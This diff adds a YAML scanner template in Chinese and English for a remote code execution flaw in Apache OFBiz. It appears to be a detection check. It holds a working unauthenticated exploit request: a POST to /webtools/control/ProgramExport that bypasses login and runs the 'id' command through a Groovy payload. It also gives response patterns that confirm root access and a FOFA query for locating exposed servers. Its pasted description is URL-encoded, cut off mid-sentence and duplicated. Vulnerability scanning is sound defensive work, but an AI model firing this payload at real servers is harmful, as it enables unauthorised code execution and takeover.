@@ -1,0 +1,119 @@
+Id:
+VulnIde: 'vuln-Tss-6881'
+Name: 'A14-2ApacheOFBiz-电子商务平台-RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/webtools/control/ProgramExport/?USERNAME=&PASSWORD=&requirePasswordChange=Y'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: */*
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      groovyProgram=throw+new+Exception('id'.execute().text);
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】A14-2ApacheOFBiz-电子商务平台-RCE
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EA14-2ApacheOFBiz-电子商务平台-RCE%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E2020年，为修复 CVE-2020-9496 增加权限校验，存在绕过。2021年，增加 Filter 用于拦截 XML-RPC 中的恶意请求，存在绕过。2023年四月，彻底删除 xmlrpc handler 以避免同类型的漏洞产生。尽管主分支在四月份已经移除了XML-RPC组件，但在Apache OFBiz的正式发布版本中，仅最新版本18.12.10彻底废除了XML-RPC功能。%3C/p%3E
+  %3Ch3%3E## %3Cstrong%3E利用特征%3C/strong%3E%3C/h3%3E
+  %3Cp%3E**流量分析：**攻击者利用这个漏洞时，会发送包含用户名和密码的 HTTP 请求到 XML-RPC 接口。在网络流量中，这可能表现为对 /webtools/control/xmlrpc 的异常访问请求。%3Cbr%3E
+  **异常请求内容：**利用 Filter 绕过机制的请求可能包含不寻常的 URI 结构，如使用分号或路径穿越技术（../）。%3Cbr%3E
+  **特定的错误日志：**在尝试进行反序列化攻击时，可能会在日志中观察到相关错误或异常信息，尤其是与 XML-RPC 组件相关的。%3C/p%3E
+  %3Ch3%3E## %3Cstrong%3E漏洞影响%3C/strong%3E%3C/h3%3E
+  %3Cp%3E**远程代码执行风险：**这个漏洞允许未授权的攻击者在服务器上执行任意代码，这可能导致数据泄露、系统被勒索或控制权被夺取等严重的安全威胁。%3Cbr%3E
+  **数据安全和业务连续性：**由于 Apache OFBiz 通常用于管理关键业务流程，此类攻击可能对业务操作产生重大影响，包括数据损坏和服务中断。%3C/p%3E
+  %3Ch3%3E影响版本：%3C/h3%3E
+  %3Cp%3EApache OFBiz < 18.12.10%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970422351280.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3EFOFA：app="Apache_OFBiz"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3E使用%3Ca href="https://github.com/vulhub/vulhub/tree/master/ofbiz/CVE-2023-51467"%3Evulhub%3
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-16703）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116703
+  https://github.com/vulhub/vulhub/tree/master/ofbiz/CVE-2023-51467
+  http://kpanda.wiki/images/2855436-20240113174033501-579301603.png
+  http://kpanda.wiki/images/2855436-20240113174033545-2003267619.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: A14-2ApacheOFBiz-电子商务平台-RCE
+    Description: |
+      【语料描述】A14-2ApacheOFBiz-电子商务平台-RCE
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EA14-2ApacheOFBiz-电子商务平台-RCE%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E2020年，为修复 CVE-2020-9496 增加权限校验，存在绕过。2021年，增加 Filter 用于拦截 XML-RPC 中的恶意请求，存在绕过。2023年四月，彻底删除 xmlrpc handler 以避免同类型的漏洞产生。尽管主分支在四月份已经移除了XML-RPC组件，但在Apache OFBiz的正式发布版本中，仅最新版本18.12.10彻底废除了XML-RPC功能。%3C/p%3E
+      %3Ch3%3E## %3Cstrong%3E利用特征%3C/strong%3E%3C/h3%3E
+      %3Cp%3E**流量分析：**攻击者利用这个漏洞时，会发送包含用户名和密码的 HTTP 请求到 XML-RPC 接口。在网络流量中，这可能表现为对 /webtools/control/xmlrpc 的异常访问请求。%3Cbr%3E
+      **异常请求内容：**利用 Filter 绕过机制的请求可能包含不寻常的 URI 结构，如使用分号或路径穿越技术（../）。%3Cbr%3E
+      **特定的错误日志：**在尝试进行反序列化攻击时，可能会在日志中观察到相关错误或异常信息，尤其是与 XML-RPC 组件相关的。%3C/p%3E
+      %3Ch3%3E## %3Cstrong%3E漏洞影响%3C/strong%3E%3C/h3%3E
+      %3Cp%3E**远程代码执行风险：**这个漏洞允许未授权的攻击者在服务器上执行任意代码，这可能导致数据泄露、系统被勒索或控制权被夺取等严重的安全威胁。%3Cbr%3E
+      **数据安全和业务连续性：**由于 Apache OFBiz 通常用于管理关键业务流程，此类攻击可能对业务操作产生重大影响，包括数据损坏和服务中断。%3C/p%3E
+      %3Ch3%3E影响版本：%3C/h3%3E
+      %3Cp%3EApache OFBiz < 18.12.10%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970422351280.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3EFOFA：app="Apache_OFBiz"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3E使用%3Ca href="https://github.com/vulhub/vulhub/tree/master/ofbiz/CVE-2023-51467"%3Evulhub%3
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-16703）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-16703)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-16703). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
